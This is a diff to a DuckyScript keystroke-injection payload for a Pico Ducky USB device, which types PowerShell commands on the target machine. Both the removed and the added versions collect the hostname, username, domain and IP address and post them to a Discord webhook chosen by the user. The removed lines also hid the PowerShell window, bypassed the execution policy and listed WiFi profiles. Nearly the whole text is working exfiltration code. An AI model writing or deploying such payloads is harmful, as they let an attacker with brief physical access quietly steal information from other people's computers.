@@ -7,66 +7,24 @@ REM REPLACE THE WEBHOOK URL WITH YOUR OWN!
 DELAY 2000
 GUI r
 DELAY 500
-STRING powershell -WindowStyle Hidden -ExecutionPolicy Bypass
+STRING powershell
 ENTER
 DELAY 1000
-STRING $webhook = "YOUR_DISCORD_WEBHOOK_URL_HERE";
+STRING $w='YOUR_DISCORD_WEBHOOK_URL_HERE'
 ENTER
-REM Gather system information
-STRING $hostname = $env:COMPUTERNAME;
+STRING $h=$env:COMPUTERNAME
 ENTER
-STRING $username = $env:USERNAME;
+STRING $u=$env:USERNAME
 ENTER
-STRING $os = (Get-WmiObject Win32_OperatingSystem).Caption;
+STRING $d=$env:USERDOMAIN
 ENTER
-STRING $ip = (Get-NetIPAddress -AddressFamily IPv4 | Where-Object {$_.InterfaceAlias -notlike "*Loopback*"} | Select-Object -First 1).IPAddress;
+STRING $i=(Get-NetIPAddress -AddressFamily IPv4 | Where-Object {$_.InterfaceAlias -notlike "*Loopback*"} | Select-Object -First 1).IPAddress
 ENTER
-STRING $mac = (Get-NetAdapter | Where-Object Status -eq 'Up' | Select-Object -First 1).MacAddress;
+STRING $msg="Hostname: $h | User: $u | Domain: $d | IP: $i"
 ENTER
-STRING $domain = $env:USERDOMAIN;
+STRING $b=ConvertTo-Json @{content=$msg}
 ENTER
-REM Get WiFi passwords
-STRING $wifiProfiles = (netsh wlan show profiles | Select-String "\:(.+)$" | ForEach-Object {$_.Matches.Groups[1].Value.Trim()});
-ENTER
-STRING $wifiData = "";
-ENTER
-STRING foreach ($profile in $wifiProfiles) { $wifiData += "$profile`n" };
-ENTER
-REM Build Discord message
-STRING $message = @"
-ENTER
-STRING **🎯 Pico Ducky Executed Successfully!**
-ENTER
-STRING ``````
-ENTER
-STRING Hostname: $hostname
-ENTER
-STRING Username: $username
-ENTER
-STRING Domain: $domain
-ENTER
-STRING OS: $os
-ENTER
-STRING IP Address: $ip
-ENTER
-STRING MAC Address: $mac
-ENTER
-STRING ``````
-ENTER
-STRING **WiFi Networks:**
-ENTER
-STRING ``````
-ENTER
-STRING $wifiData
-ENTER
-STRING ``````
-ENTER
-STRING "@;
-ENTER
-REM Send to Discord
-STRING $payload = @{content=$message} | ConvertTo-Json;
-ENTER
-STRING Invoke-RestMethod -Uri $webhook -Method Post -Body $payload -ContentType 'application/json';
+STRING Invoke-RestMethod -Uri $w -Method Post -Body $b -ContentType 'application/json'
 ENTER
 STRING exit
 ENTER
